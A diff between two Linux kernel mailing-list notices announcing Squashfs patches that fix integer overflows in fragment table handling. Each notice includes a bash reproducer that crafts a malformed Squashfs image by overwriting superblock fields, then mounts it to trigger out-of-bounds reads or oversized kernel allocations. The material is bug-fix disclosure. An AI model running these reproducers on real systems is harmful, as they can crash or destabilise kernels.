@@ -1,49 +1,49 @@
 Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=100.103.45.18
 ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1796863078;
-	b=WOp4v/ujBPiuG8r3U78k8uYCB7sGN+mdBStCl3iSyeFRkFUILGAezZeu8+f+nCTPSvbQ
-	 LipqMuTYeu5+sWvCQ5SZz4UA5I9ihJ6ElTcMX67vKOk0PbPOb7TSIUtpORoQYRPvBlubm
-	 EuE+q89b1SejVFMalILlxpFkoWQNcino8s85p5HzWAjTMMPXXI/pWIEnBHHzJLFLBCo3q
-	 Uyfr1bwzcWkXMemoyysFGUFlM4MUFWgWxx9tO/8n/yhIk7ldOy11gBPz8WKapyUKpU9go
-	 QHKzJoU2yFGOyERSNFafzgRJer2J93BmXWpbz8yxwFVibokKGf9LVq2QncqZZjLXhcA==
+	t=1796863080;
+	b=xUzAKTj6pbLBs4SiPHrVRuABN62p7e28Hj9qZLZaRo8PT+KJr7nbPaPNAY+Y0t2ML4oT
+	 tKdPY5wwMXnXrPGMU5esmpn16dI5fMK3c1hV6BDAwiusDWFrI1iI66VL67cRu5G32eh19
+	 b9NWRn14RzKdQpf2CqGs+27//U/2LUhTmkenweE/vb0/R9gUCQNG3QqX+2V7Wu21AS/d8
+	 W06rJ5/ZEyk8mLRJ0zEoyHzNZ9dj22c/XrfTYhG2IaJBjgtTo+b3Yd6F6RpNwumH+anQa
+	 B6txVzVLJ54aes5TWuJ14fNlm6hyBHnFuF6LHjN1BFjCse9VnvVNaQgDsOAH7VuMqxw==
 ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1796863078;
+	a=rsa-sha256; c=relaxed/relaxed; t=1796863080;
 	h=Received:DKIM-Signature:Date:To:From:In-Reply-To:References:Subject:
 	 Message-Id;
-	bh=cnXZ7J3DK4JJpWVdBkERb8mH27+pWO9tv6UqhOgkVCk=;
-	b=FAiUIPTdL21p7rkiyTrmCjxVkZrhcBvBrJ7giOkS1AdR0KNaVJAs+RQcZM5gjhXwwAUR
-	 3I7Lv63WPsULAlqv1p2C7eMNfzs1rF1jr1PtiCUcb4pgCoF5luq7v2kSn1ohJCY3AEels
-	 Ctdg6A8iWiuhhwkJjqkZGB5SuBYCgJyUz9C5jayW3CgVOKz6+ot4et/BLdNJ//R8JGaPl
-	 UzfnGYSHJL+O3Uzl7q6YaBKTxEU9gXzqhHpeCUyB/V+LTZaA/hV9n5Gr+dI66jeAMAeTw
-	 f9pC17x8fHiVfmGOdenlwr4zUEMNAmTxhwoXpipjqEiWqejk/N4v78Dem+aBrBOOFAQ==
+	bh=pmCsbSpXi257MuMVe2FiE+RYh0MOjWCvCVU8Vu/LL3U=;
+	b=nzYoQKrdz0mE4PLi9SEJM34tB9M7K1zv0Ni2d4xtDHOjjNrKEvMw5VB8Tuc89RSDglJ7
+	 4OOTBLt/t51eJ5kJ18fhQhYgg9cidpezCb2XG9jjcIbdhef+/Q1KG3noizH8O5YKJOKKU
+	 sLZeYIxWZ4Q4IhA7GG+LeRmXBzMgtYP+tIx0SZr9pXLrli9Y93OqObOTdnRpz+N8OSZpi
+	 +inSfa290myAnujpLbaq0oDhsadEbFyz3qN7Ntz/WlQJnMBa4JO8R7G2/+cPfF3TxO4p6
+	 6oZs9nEVQll392XpsNN3NwCXoTs/tUe/gFNdzPV4xYfoDcJTPROWLgoJAFjfL8VCPIw==
 ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
-	dkim=pass header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=xtmiQZ2j;
+	dkim=pass header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=1Dd1eJog;
 	arc=none smtp.remote-ip=100.103.45.18
 Received: from smtp.kernel.org (quasi.space.kernel.org [100.103.45.18])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1))
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id E5EB0606A31D
-	for <mm-commits@vger.kernel.org>; Thu, 10 Dec 2026 00:37:57 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 117AA606A31A
+	for <mm-commits@vger.kernel.org>; Thu, 10 Dec 2026 00:37:59 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (1024-bit key) header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=xtmiQZ2j
-Received: by smtp.kernel.org (Postfix) with ESMTPSA id 683A31F0092B;
-	Thu, 10 Dec 2026 00:37:57 +0000 (UTC)
+	dkim=pass (1024-bit key) header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=1Dd1eJog
+Received: by smtp.kernel.org (Postfix) with ESMTPSA id 9D0111F0092B;
+	Thu, 10 Dec 2026 00:37:59 +0000 (UTC)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-	d=linux-foundation.org; s=korg; t=1796863077;
-	bh=cnXZ7J3DK4JJpWVdBkERb8mH27+pWO9tv6UqhOgkVCk=;
+	d=linux-foundation.org; s=korg; t=1796863079;
+	bh=pmCsbSpXi257MuMVe2FiE+RYh0MOjWCvCVU8Vu/LL3U=;
 	h=Date:To:From:In-Reply-To:References:Subject;
-	b=xtmiQZ2jeriBpVyoApLFi3bxFPDDr3DSiZuLh2kcYE82K0ksQNVwzsqsubZzbQSGu
-	 naELiaJrdbvNcClGhcWRpiQPLpKwrr28ihbI2HZHSqjh4VeGCAKQgfKkOz8k1HZnjO
-	 CstcsxqCgG9HbqqZTgv4aKIjUsvPEOL9COdvpUz0=
-Date: Wed, 09 Dec 2026 16:37:57 -0800
+	b=1Dd1eJogmEu8uPDV+eYN+rmJ1TyJOpheicYewPmoDsgu3Y1ypqfT++IGQd6zRrWXz
+	 tfuUZkRhkipesRQm4P+Nh2WXuvJ7/0aFtAByyz9xON2sT0yf1tk/OqbS9RXUsU4bwE
+	 J4dDomrZpi5XZg3Q6ZqDzz1yufyumauFxpjnyouA=
+Date: Wed, 09 Dec 2026 16:37:59 -0800
 To: mm-commits@vger.kernel.org,phillip@squashfs.org.uk,
 	akpm@linux-foundation.org
 From: Andrew Morton <akpm@linux-foundation.org>
-In-Reply-To: <20261209235049.821595-11-phillip@squashfs.org.uk>
-References: <20261209235049.821595-11-phillip@squashfs.org.uk>
-Subject: + squashfs-fix-fragment-bytes-overflow-on-32-bit-architectures.patch added to mm-nonmm-unstable branch
-Message-Id: <20261210003757.683A31F0092B@smtp.kernel.org>
+In-Reply-To: <20261209235049.821595-12-phillip@squashfs.org.uk>
+References: <20261209235049.821595-12-phillip@squashfs.org.uk>
+Subject: + squashfs-fix-fragment-index-table-length-too-large-exploit.patch added to mm-nonmm-unstable branch
+Message-Id: <20261210003759.9D0111F0092B@smtp.kernel.org>
 X-Mailing-List: mm-commits@vger.kernel.org
 List-Id: <mm-commits.vger.kernel.org>
 List-Post: <mailto:mm-commits@vger.kernel.org>
@@ -55,12 +55,12 @@ Precedence: list
 
 
 The patch titled
-     Subject: Squashfs: fix fragment bytes overflow on 32-bit architectures
+     Subject: Squashfs: fix fragment index table length too large exploit
 has been added to the -mm mm-nonmm-unstable branch.  Its filename is
-     squashfs-fix-fragment-bytes-overflow-on-32-bit-architectures.patch
+     squashfs-fix-fragment-index-table-length-too-large-exploit.patch
 
 This patch will shortly appear at
-     https://git.kernel.org/pub/scm/linux/kernel/git/akpm/25-new.git/tree/patches/squashfs-fix-fragment-bytes-overflow-on-32-bit-architectures.patch
+     https://git.kernel.org/pub/scm/linux/kernel/git/akpm/25-new.git/tree/patches/squashfs-fix-fragment-index-table-length-too-large-exploit.patch
 
 This patch will later appear in the mm-nonmm-unstable branch at
     git://git.kernel.org/pub/scm/linux/kernel/git/akpm/mm
@@ -79,44 +79,62 @@ and is updated there most days
 
 ------------------------------------------------------
 From: Phillip Lougher <phillip@squashfs.org.uk>
-Subject: Squashfs: fix fragment bytes overflow on 32-bit architectures
-Date: Wed, 09 Dec 2026 23:50:36 +0000
+Subject: Squashfs: fix fragment index table length too large exploit
+Date: Wed, 09 Dec 2026 23:50:37 +0000
 
-In helper function squashfs_fragment_bytes() the u32 fragments
-variable is multiplied by sizeof(struct squashfs_fragment_enty).
+An attacker can manipulate the fragment count and the fragment table
+start values in the superblock, and force the code to kmalloc()
+a 4 Mbyte memory region, or try to allocate larger values which
+will fail with a warning, and which will panic the kernel if panic on
+warn is set.
 
-On a 32-bit architecture the type of sizeof() is a 32-bit unsigned
-integer, which means the computation will overflow for fragments
-values above 268435455.
+If the allocation succeeds, these invalid values will be caught when the
+code tries to read the data from disk, but, this leaves a small time
+window where the 4 Mbyte block is allocated before being freed when
+the mount of the filesystem fails.
 
-The knock-on effect is the size of the in memory fragment index
-table will be incorrectly computed, and a much smaller than expected
-index table will be allocated and read into memory.
+The exploit relies on arithmetic overflow to evade the following sanity
+check:
 
-Later when a fragment index beyond this is looked up in this table,
-this will produce an out of bounds access.
+	if (fragment_table_start + length > next_table)
 
-The fix is to explicitly widen the fragments variable to a long long
-in the squashfs_fragment_bytes() helper function.
+Specifically, the values of fragment_table_start and length can be
+chosen so that they overflow an unsigned long long, and so appear less
+than next_table.
+
+Typically, the maximum memory that can be allocated with kmalloc() is
+4 Mbytes.  So if length is 4 Mbytes, this means fragment_table_start
+needs to be 2^64 - 4 Mbytes, to achieve overflow and produce a zero
+length.
+
+This value is beyond the end of any block device, because the maximum
+block device is 2^63 - 512 in size (LLONG_MAX >> 9 sectors of 512
+bytes).
+
+In practice this means such a large value will be caught when the code
+immediately after allocation tries to read the data off disk:
+
+ 	table = squashfs_read_table(sb, fragment_table_start, length);
+
+However, the code should check for validity before allocating a large
+kmalloc() area, because such allocations can cause memory pressure or
+cause the kernel to panic.
+
+This commit checks that fragment_table_start is not too large, and
+ensures arithmetic overflow does not occur.
 
 Reproducer
 =========
 
-The following script when run on a 32-bit x86 kernel (which lacks
-KASAN support) will produce an I/O error.  On a 32-bit ARM kernel
-with KASAN enabled, the out of bounds access will also produce a
-KASAN report.
+The following script if the eploit works, will fail with the mount
+error
 
-[  193.817260] ==================================================================
-[  193.818057] BUG: KASAN: slab-out-of-bounds in squashfs_frag_lookup+0x23c/0x264
-[  193.820408] Read of size 8 at addr cc126708 by task stat/357
-[  193.820720]
-[  193.821675] CPU: 3 UID: 0 PID: 357 Comm: stat Not tainted 7.2.0-13187-g66498c75b4f8 #113 VOLUNTARY
+mount: attempt to access beyond end of device
 
 =================================================================
 #!/bin/bash
 
-ARGS="-no-duplicates -no-sparse -no-hardlinks -quiet -no-progress"
+ARGS="-quiet -no-progress"
 
 finish() {
 	popd 2>&1 > /dev/null
@@ -124,25 +142,15 @@ finish() {
 	exit 1
 }
 
-# Create a Squashfs filesystem with 1026 files and 513 fragments.
-# This will create a two entry Squashfs fragment index table.
+# Create a Squashfs filesystem with a single file.
 #
 DIR=$(mktemp -d)
 
 pushd $DIR 2>&1 > /dev/null
 
-# Create a Squashfs pseudo file which is fed to Mksquashfs
-echo Create a Squashfs pseudo file which is fed to Mksquashfs
-
-dd if=/dev/urandom of=urandom bs=1024 count=50 status=none
-for i in $(seq 1 1026); do
-	echo "$i l urandom" >> pseudo
-done
-
-# Create the Squashfs filesystem
 echo Create the Squashfs filesystem
 
-if ! mksquashfs - img.sqsh -pf pseudo -p "/ d 0777 0 0" $ARGS; then
+if ! mksquashfs - img.sqsh -p "/ d 0777 0 0" -p "/file f 0777 0 0 echo hello" $ARGS; then
 	echo Failed to create Squashfs filesystem
 	finish
 
@@ -151,60 +159,69 @@ fi
 # The fragments field (fragment count) in the superblock is at offset
 # 16 bytes.
 #
-# Over-write the fragments count with 268,435,457 little-endian.  On a
-# 32-bit architecture, this when multiplied by 16 will overflow, giving
-# the value 16.
+# Over-write the fragments count with 268,435,456 little-endian.
+# This will make the kernel try to kmalloc() 4 Mbytes to hold the
+# fragment index table.
 #
-# Ultimately this will cause the kernel code to create and read a single
-# entry index table (where in fact the table has two entries).
-#
-# Then stating file 999 which has a fragment id in the second index,
-# will cause an out of bounds access.
 
-# Write 268,435,457 in little-endian format to file
-/usr/bin/echo -en "\x01\x00\x00\x10" > file
+# Write 268,435,456 in little-endian format to file
+/usr/bin/echo -en "\x00\x00\x00\x10" > file
 
 # Over-write the fragments count in the superblock
 echo Over-write the fragments count in the superblock
 
 dd bs=1 seek=16 if=file of=img.sqsh count=4 conv=notrunc status=none
 
+# The fragment table start (start of the index table) in the superblock
+# is at offset 80 bytes.
+#
+# Over-write the value with 2^64 - 4 Mbytes little-endian.
+# This value with the index table length will overflow an unsigned
+# long long, giving the value 0.  This will evade the sanity check.
+
+# Write 2^64 - 4 Mbytes in little-endian format to file
+/usr/bin/echo -en "\x00\x00\xc0\xff\xff\xff\xff\xff" > file
+
+# Over-write the fragment table start in the superblock
+echo Over-write the fragment table start in the superblock
+
+dd bs=1 seek=80 if=file of=img.sqsh count=8 conv=notrunc status=none
+
 # Mount the filesystem to /mnt
 echo Mount the filesystem to /mnt
+
+# If the eploit works, the mount will fail with
+# mount: attempt to access beyond end of device
 
 if ! mount -t squashfs img.sqsh /mnt; then
 	echo Mount of Squashfs filesystem failed
 	finish
 fi
 
-# Stat file 999
-echo Stat file 999
-
-stat /mnt/999
-
 popd 2>&1 > /dev/null
 
 rm -rf $DIR
 =================================================================
 
-Link: https://patch.msgid.link/20261209235049.821595-11-phillip@squashfs.org.uk
+Link: https://patch.msgid.link/20261209235049.821595-12-phillip@squashfs.org.uk
 Signed-off-by: Phillip Lougher <phillip@squashfs.org.uk>
 Signed-off-by: Andrew Morton <akpm@linux-foundation.org>
 
- fs/squashfs/squashfs_helpers.h |    2 +-
- 1 file changed, 1 insertion(+), 1 deletion(-)
+ fs/squashfs/fragment.c |    3 ++-
+ 1 file changed, 2 insertions(+), 1 deletion(-)
 
---- a/fs/squashfs/squashfs_helpers.h~squashfs-fix-fragment-bytes-overflow-on-32-bit-architectures
-+++ a/fs/squashfs/squashfs_helpers.h
-@@ -55,7 +55,7 @@ static inline s64 squashfs_mkinode(u32 s
- /* fragment and fragment table defines */
- static inline s64 squashfs_fragment_bytes(u32 fragments)
- {
--	return fragments * sizeof(struct squashfs_fragment_entry);
-+	return (s64) fragments * sizeof(struct squashfs_fragment_entry);
- }
+--- a/fs/squashfs/fragment.c~squashfs-fix-fragment-index-table-length-too-large-exploit
++++ a/fs/squashfs/fragment.c
+@@ -72,7 +72,8 @@ __le64 *squashfs_read_fragment_index_tab
+ 	 * this check also traps instances where fragment_table_start is
+ 	 * incorrectly larger than the next table start
+ 	 */
+-	if (fragment_table_start + length > next_table)
++	if (fragment_table_start >= next_table ||
++				length > (next_table - fragment_table_start))
+ 		return ERR_PTR(-EINVAL);
  
- static inline s32 squashfs_fragment_index(u32 fragments)
+ 	table = squashfs_read_table(sb, fragment_table_start, length);
 _
 
 Patches currently in -mm which might be from phillip@squashfs.org.uk are
